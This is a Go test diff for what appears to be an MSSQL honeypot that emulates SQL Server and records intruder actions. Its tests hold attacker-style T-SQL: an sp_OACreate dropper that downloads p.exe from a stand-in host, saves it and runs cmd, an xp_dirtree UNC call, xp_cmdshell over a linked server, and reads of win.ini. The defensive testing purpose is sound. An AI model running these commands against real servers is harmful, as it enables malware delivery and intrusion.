@@ -293,10 +293,10 @@ func TestDroppedCodeIsKept(t *testing.T) {
 	}
 	c.batch("INSERT INTO t VALUES (0x4d5a" + strings.Repeat("90", 2000) + ")")
 	c.batch(`EXEC xp_dirtree '\\198.51.100.9\share', 1, 1`)
-	var kinds []string
+	var kinds, files []string
 	var tables int
 	for _, e := range c.events() {
-		kinds = append(kinds, string(e.Kind))
+		kinds, files = append(kinds, string(e.Kind)), append(files, e.File)
 		if e.Kind == event.FileUpload && e.File == "evil.dll" && (e.Size != int64(len(dll)) || e.Data["saved"] != true) {
 			t.Errorf("%+v", e)
 		}
@@ -307,6 +307,9 @@ func TestDroppedCodeIsKept(t *testing.T) {
 			t.Errorf("tags %v", e.Tags)
 		}
 	}
+	if !slices.Contains(files, "evil.dll") {
+		t.Errorf("the assembly was not kept: %q", files)
+	}
 	if tables != 1 {
 		t.Errorf("a program in a table was kept %d times", tables)
 	}
@@ -314,6 +317,35 @@ func TestDroppedCodeIsKept(t *testing.T) {
 		if !slices.Contains(kinds, k) {
 			t.Errorf("no %s in %v", k, kinds)
 		}
+	}
+}
+
+// What bots do where xp_cmdshell is off: they fetch a program with one object and save it with another.
+func TestDropperWithObjects(t *testing.T) {
+	c := dial(t)
+	c.enter()
+	a := c.batch(`DECLARE @x INT, @h INT, @b VARBINARY(MAX), @m VARCHAR(255), @s VARCHAR(255);
+		EXEC sp_OACreate 'MSXML2.ServerXMLHTTP', @x OUTPUT;
+		EXEC sp_OAMethod @x, 'open', NULL, 'GET', 'http://203.0.113.31/p.exe', 'false';
+		EXEC @h = sp_OAMethod @x, 'send';
+		EXEC sp_OAGetErrorInfo @x, @s OUTPUT, @m OUTPUT;
+		SELECT @h, @m`)
+	if s := a.String(); !strings.Contains(s, "[-2147012894] [The operation timed out]") && !strings.Contains(s, "[-2147012894 The operation timed out]") {
+		t.Errorf("the request: %v", a)
+	}
+	c.batch(`DECLARE @s INT; EXEC sp_OACreate 'ADODB.Stream', @s OUT; EXEC sp_OASetProperty @s, 'Type', 1; EXEC sp_OAMethod @s, 'Open'; EXEC sp_OAMethod @s, 'Write', NULL, 0x4d5a9000; EXEC sp_OAMethod @s, 'SaveToFile', NULL, 'C:\ProgramData\p.exe', 2`)
+	a = c.batch(`DECLARE @s INT, @e INT, @t INT, @o VARCHAR(8000); EXEC sp_OACreate 'WScript.Shell', @s OUT; EXEC sp_OAMethod @s, 'Exec', @e OUT, 'cmd /c dir /b C:\ProgramData\p.exe'; EXEC sp_OAMethod @e, 'StdOut', @t OUT; EXEC sp_OAMethod @t, 'ReadAll', @o OUT; SELECT @o`)
+	if s := a.String(); !strings.Contains(s, "p.exe") {
+		t.Errorf("the program is not there: %v", a)
+	}
+	var got []string
+	for _, e := range c.events() {
+		if e.Kind == event.Download || e.Kind == event.FileUpload {
+			got = append(got, e.URL+e.File)
+		}
+	}
+	if !slices.Equal(got, []string{"http://203.0.113.31/p.exe", `C:\ProgramData\p.exe`}) {
+		t.Errorf("recorded %q", got)
 	}
 }
 
@@ -368,19 +400,23 @@ func TestWindowsLogin(t *testing.T) {
 	c := dial(t)
 	b := login7(c.version, "", "")
 	b[25] |= 0x80
-	one := append([]byte("NTLMSSP\x00\x01\x00\x00\x00"), make([]byte, 28)...)
+	n := &ntlm.Client{User: "bob", Domain: "CORP", Pass: "Password1"}
+	one := n.Hello()
 	le.PutUint16(b[78:], uint16(len(b)))
 	le.PutUint16(b[80:], uint16(len(one)))
 	c.send(typeLogin, append(b, one...))
-	if r := c.reply(); r[0] != 0xed || ntlm.Find(r) == nil {
+	r := c.reply()
+	if r[0] != 0xed || ntlm.Find(r) == nil {
 		t.Fatalf("% x", r)
 	}
-	three := append([]byte("NTLMSSP\x00\x03\x00\x00\x00"), make([]byte, 52)...)
-	le.PutUint16(three[36:], 3)
-	le.PutUint32(three[40:], 64)
-	c.send(typeSSPI, append(three, "bob"...))
+	c.send(typeSSPI, n.Answer(r))
 	if r := c.reply(); r[0] != 0xe3 {
 		t.Errorf("% x", r)
+	}
+	for _, e := range c.events() {
+		if h, _ := e.Data["netntlmv2"].(string); e.Kind == event.Login && (e.User != `CORP\bob` || e.Password != "Password1" || !strings.HasPrefix(h, "bob::CORP:")) {
+			t.Errorf("%+v", e)
+		}
 	}
 }
 
@@ -443,7 +479,9 @@ func FuzzSQL(f *testing.F) {
 	f.Cleanup(stop)
 	s, _ := New(d)
 	for _, q := range []string{"SELECT name, 1 FROM sys.databases WHERE name = 'a' AND dbid IN (1,2)", "IF EXISTS (SELECT 1) EXEC('a') ELSE PRINT N'x'", "DECLARE @a int=1, @b varchar(9) SET @a=@a+1 EXEC sp_configure 'x', @a OUTPUT",
-		"CREATE ASSEMBLY a FROM 0x4d5a WITH PERMISSION_SET=UNSAFE", "SELECT CAST(name AS varchar(9)) + SUBSTRING('abc',2,1) x, (SELECT TOP 1 name FROM sys.databases) FROM sys.databases ORDER BY 1 UNION SELECT 1,2", "EXEC @r = sp_OAMethod @o, 'x(\"y\")'"} {
+		"CREATE ASSEMBLY a FROM 0x4d5a WITH PERMISSION_SET=UNSAFE", "SELECT CAST(name AS varchar(9)) + SUBSTRING('abc',2,1) x, (SELECT TOP 1 name FROM sys.databases) FROM sys.databases ORDER BY 1 UNION SELECT 1,2", "EXEC @r = sp_OAMethod @o, 'x(\"y\")'",
+		"create table t(a int identity, b varchar(9)) insert into t(b) values ('x'),(1) update t set b = b + 'y' where a = 1 delete from t where a > 1 select a into #u from t drop table #u truncate table t", "BEGIN TRY select 1/0 END TRY BEGIN CATCH THROW END CATCH",
+		"EXECUTE AS LOGIN='sa' REVERT SELECT * FROM OPENROWSET(BULK 'C:\\x', SINGLE_CLOB) a JOIN b ON a.c=b.c WHERE a.d=1", "bulk insert t from 'C:\\Windows\\win.ini'", "INSERT t EXEC sp_who RAISERROR('a',16,1)"} {
 		f.Add(q)
 	}
 	f.Fuzz(func(_ *testing.T, q string) {
@@ -491,3 +529,77 @@ func (discard) Read([]byte) (int, error)         { return 0, io.EOF }
 func (discard) Write(p []byte) (int, error)      { return len(p), nil }
 func (discard) SetReadDeadline(time.Time) error  { return nil }
 func (discard) SetWriteDeadline(time.Time) error { return nil }
+
+// What impacket's client asks before each prompt and for its enum_ commands, and what droppers wrap their work in.
+func TestToolsAndTables(t *testing.T) {
+	c := dial(t)
+	c.enter()
+	for _, q := range [][2]string{
+		{`select system_user + SPACE(2) + current_user as "username"`, "[username] [[sa  dbo]] [] []"},
+		{"EXECUTE AS LOGIN = N'render_app'; select system_user; REVERT; select system_user", "[] [[render_app] [sa]] [] []"},
+		{"EXEC AS USER = 'dbo'; select 1", "[] [[1]] [] []"},
+		{"EXECUTE AS LOGIN = 'nobody'", "[] [] [15406: Cannot execute as the server principal because the principal \"nobody\" does not exist, this type of principal cannot be impersonated, or you do not have permission.] []"},
+		{"BEGIN TRY select 1/0 END TRY BEGIN CATCH select ERROR_NUMBER(), ERROR_MESSAGE() END CATCH select 2", "[] [[8134 Divide by zero error encountered.] [2]] [] []"},
+		{"BEGIN TRY EXEC('select * from nope') select 9 END TRY BEGIN CATCH BEGIN TRY THROW 50001, 'x', 1 END TRY BEGIN CATCH PRINT ERROR_MESSAGE() END CATCH END CATCH; select 3", "[] [[3]] [] [0: x]"},
+		{"BEGIN TRY select 1 END TRY BEGIN CATCH select 2 END CATCH", "[] [[1]] [] []"},
+		{"BEGIN TRY select * from nope END TRY BEGIN CATCH THROW; END CATCH", "[] [] [208: Invalid object name 'nope'.] []"},
+		{"RAISERROR('gone', 16, 1)", "[] [] [50000: gone] []"},
+		{"select r.name, r.type_desc, sl.sysadmin, sl.securityadmin, sl.bulkadmin from master.sys.server_principals r left join master.sys.syslogins sl on sl.sid = r.sid where r.type in ('S','E') and r.name = 'sa'", "[name type_desc sysadmin securityadmin bulkadmin] [[sa SQL_LOGIN 1 0 0]] [] []"},
+		{"SELECT 'LOGIN' as 'execute as','' AS 'database', pe.permission_name, pr.name FROM sys.server_permissions pe JOIN sys.server_principals pr ON pe.grantee_principal_id = pr.principal_Id WHERE pe.type = 'IM'", "[execute as database permission_name name] [] [] []"},
+		{"select create_date from sys.server_principals where name = 'sa'", "[create_date] [[55930000e4389700]] [] []"},
+		{"create table t1(id int identity(1,1) primary key, [output] varchar(8000), constraint c unique (id))", "[] [] [] []"},
+		{"insert into t1([output]) values ('a'),('b' + 'c'); select * from t1 where id > 1", "[id output] [[2 bc]] [] []"},
+		{"insert t1 exec xp_cmdshell 'echo hi'; select [output] from t1", "[output] [[a] [bc] [hi] [NULL]] [] []"},
+		{"update t1 set [output] = [output] + '!' where id = 1; delete from t1 where id = 2; select * from master.dbo.t1", "[id output] [[1 a!] [3 hi] [4 NULL]] [] []"},
+		{"select id into #t from t1; if object_id('tempdb..#t') is not null select count(*) from #t; drop table #t; select * from #t", "[] [[3]] [208: Invalid object name '#t'.] []"},
+		{"create table t1(a int)", "[] [] [2714: There is already an object named 't1' in the database.] []"},
+		{"insert into t1 values (1,2,3)", "[] [] [213: Column name or number of supplied values does not match table definition.] []"},
+		{"truncate table t1; insert into t1 select name from sys.databases where database_id < 3; select id from t1", "[id] [[1] [2]] [] []"},
+		{"create table f(l varchar(max)); bulk insert f from 'C:\\Windows\\win.ini'; select top 1 * from f", "[l] [[; for 16-bit app support]] [] []"},
+		{"drop table if exists t1; drop table t1", "[] [] [3701: Cannot drop the table 't1', because it does not exist or you do not have permission.] []"},
+		{"SELECT * FROM OPENQUERY([nowhere], 'select 1')", "[] [] [7202: Could not find server 'nowhere' in sys.servers. Verify that the correct server name was specified. If necessary, execute the stored procedure sp_addlinkedserver to add the server to sys.servers.] []"},
+		{"EXEC sp_addlinkedserver 'x1'; EXEC ('xp_cmdshell ''whoami''') AT x1", "[] [] [7416: Access to the remote server is denied because no login-mapping exists.] []"},
+	} {
+		if a := c.batch(q[0]); a.String() != q[1] {
+			t.Errorf("%s\n got %v\nwant %s", q[0], a, q[1])
+		}
+	}
+	if a := c.batch("SELECT BulkColumn FROM OPENROWSET(BULK N'C:\\Windows\\win.ini', SINGLE_CLOB) AS x"); len(a.rows) != 1 || !strings.Contains(a.rows[0][0], "16-bit") {
+		t.Errorf("a file: %v", a)
+	}
+	if a := c.batch("EXEC sp_linkedservers"); len(a.rows) != 3 || a.rows[2][0] != "x1" {
+		t.Errorf("links: %v", a)
+	}
+	c.batch("SELECT * FROM OPENROWSET('SQLNCLI', '203.0.113.7'; 'sa'; 'hunter2', 'select 1')")
+	c.batch("CREATE LOGIN eve WITH PASSWORD = 'x'")
+	if a := c.batch("select sysdatetimeoffset(), default_domain(), loginproperty('sa', 'IsLocked'), srvproduct from master..sysservers where srvid = 0; select 1 from sys.server_principals where name = 'eve' and create_date > '2020'"); len(a.errors) > 0 || len(a.rows) != 2 {
+		t.Errorf("small ones: %v", a)
+	}
+	asked := false
+	for _, e := range c.events() {
+		asked = asked || e.Kind == "mssql.openrowset" && strings.Contains(fmt.Sprint(e.Data["arguments"]), "hunter2")
+	}
+	if !asked {
+		t.Error("the password for another server is not recorded")
+	}
+}
+
+func TestTablesAreBounded(t *testing.T) {
+	c := dial(t)
+	c.enter()
+	c.batch("create table big(a varchar(max))")
+	fill := "DECLARE @a varchar(max) = REPLICATE('a', 8000) SET @a=@a+@a+@a+@a+@a+@a+@a+@a "
+	var a answer
+	for range 30 {
+		if a = c.batch(fill + "insert into big values (@a),(@a)"); len(a.errors) > 0 {
+			break
+		}
+	}
+	if len(a.errors) != 1 || !strings.HasPrefix(a.errors[0], "1105:") {
+		t.Errorf("%v", a.errors)
+	}
+	c.batch("delete from big")
+	if a = c.batch(fill + "insert into big values (@a)"); len(a.errors) > 0 {
+		t.Errorf("what was deleted still counts: %v", a.errors)
+	}
+}
